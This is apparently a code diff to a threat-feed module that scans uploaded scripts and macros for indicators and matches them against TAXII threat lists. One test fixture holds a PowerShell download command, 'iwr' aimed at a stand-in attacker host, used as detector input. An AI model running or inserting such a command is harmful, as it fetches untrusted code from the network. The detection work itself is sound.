@@ -1,6 +1,7 @@
 //! Threat feeds. Fetches indicators over TAXII 2.1 and checks scripts against them, both when they're
 //! uploaded and again when a feed changes. Everything a feed sends is untrusted.
 use crate::{
+    intake::Reading,
     outcome::When,
     web::{self, WebError},
     AppState,
@@ -584,8 +585,11 @@ pub(crate) async fn explain(
     tenant.techniques(&feeds, &wanted).await
 }
 /// What a file is and mentions. Slow for a very large script, so never call it on an async thread.
-fn read_script(content: &[u8]) -> (Vec<Observable>, bool) {
-    let text = brigalow_crypto::authenticode::source(content).unwrap_or_default();
+fn read_file(name: &str, content: &[u8]) -> (Vec<Observable>, bool) {
+    let mut text = brigalow_crypto::artifact::source(name, content).unwrap_or_default();
+    if brigalow_core::intake::is_macro(name) {
+        text = brigalow_core::macros::spoken(&text);
+    }
     let (mut all, too_many) = intel::observables(&text);
     let file = [
         (Kind::Sha256, format!("{:x}", sha2::Sha256::digest(content))),
@@ -604,10 +608,10 @@ pub(crate) async fn check(
     feeds: &[Arc<Feed>],
     tenant: &Tenant,
     id: Uuid,
-    content: Vec<u8>,
+    (name, content): (String, Vec<u8>),
     report: &Report,
 ) -> Result<(Vec<Finding>, Compared), brigalow_store::Error> {
-    let (mut all, too_many) = tokio::task::spawn_blocking(move || read_script(&content))
+    let (mut all, too_many) = tokio::task::spawn_blocking(move || read_file(&name, &content))
         .await
         .map_err(|_| brigalow_store::Error::Invalid)?;
     // Addresses the script really tried to reach, however it hid them in the code.
@@ -720,8 +724,9 @@ pub async fn run(store: Store, org: Uuid, feeds: Vec<Arc<Feed>>) {
 pub async fn tick(tenant: &Tenant, feeds: &[Arc<Feed>]) -> Result<(), brigalow_store::Error> {
     // Scripts from before there were feeds, a few at a time.
     for id in tenant.unread_scripts().await? {
-        if let Some((_, content)) = tenant.intake(id).await? {
-            let (all, _) = tokio::task::spawn_blocking(move || read_script(&content))
+        if let Some((listed, content)) = tenant.intake(id).await? {
+            let name = listed.intake.name;
+            let (all, _) = tokio::task::spawn_blocking(move || read_file(&name, &content))
                 .await
                 .map_err(|_| brigalow_store::Error::Invalid)?;
             tenant.save_observables(id, &all).await?;
@@ -758,12 +763,13 @@ pub(crate) struct Indicators {
     pub file: String,
     pub addresses: String,
     pub sandbox: String,
-    pub shown: Vec<Mentioned>,
+    /// Each address, and where it is.
+    pub shown: Vec<(String, String)>,
     /// Name, number of entries, and when each list was last known to be right.
     pub lists: Vec<(String, String, When)>,
 }
 /// `None` until the checks have finished.
-pub(crate) fn indicators(intake: &Intake) -> Option<Indicators> {
+pub(crate) fn indicators(intake: &Intake, reading: &Reading) -> Option<Indicators> {
     let report = intake.report.as_ref()?;
     let none = Compared::default();
     let compared = intake.compared.as_ref().unwrap_or(&none);
@@ -818,7 +824,9 @@ pub(crate) fn indicators(intake: &Intake) -> Option<Indicators> {
             (n, _) if any_lists => format!("{n} compared. None are on a threat list"),
             (n, _) => format!("{n} found, but not compared with a threat list"),
         },
-        sandbox: if !tried.is_empty() {
+        sandbox: if brigalow_core::intake::is_macro(&intake.name) {
+            "Not run. Brigalow can\u{2019}t run macros, so reading them is the main check".into()
+        } else if !tried.is_empty() {
             let more = tried.len().saturating_sub(10);
             tried.truncate(10);
             let more = if more > 0 {
@@ -834,7 +842,14 @@ pub(crate) fn indicators(intake: &Intake) -> Option<Indicators> {
         } else {
             "It didn\u{2019}t try to connect to anything".into()
         },
-        shown: compared.shown.clone(),
+        shown: compared
+            .shown
+            .iter()
+            .map(|m| {
+                let place = m.line.map(|l| reading.place(l)).unwrap_or_default();
+                (m.value.clone(), place)
+            })
+            .collect(),
         lists: compared
             .loaded()
             .filter_map(|l| Some((l.name.clone(), thousands(l.entries), When(l.updated?))))
@@ -1099,7 +1114,7 @@ mod tests {
     }
     #[test]
     fn a_script_is_known_by_all_three_fingerprints() {
-        let (all, _) = read_script(b"iwr https://evil.example/x");
+        let (all, _) = read_file("a.ps1", b"iwr https://evil.example/x");
         let kinds: Vec<_> = all.iter().map(|o| o.kind).collect();
         for kind in [Kind::Sha256, Kind::Sha1, Kind::Md5, Kind::Domain, Kind::Url] {
             assert!(kinds.contains(&kind));
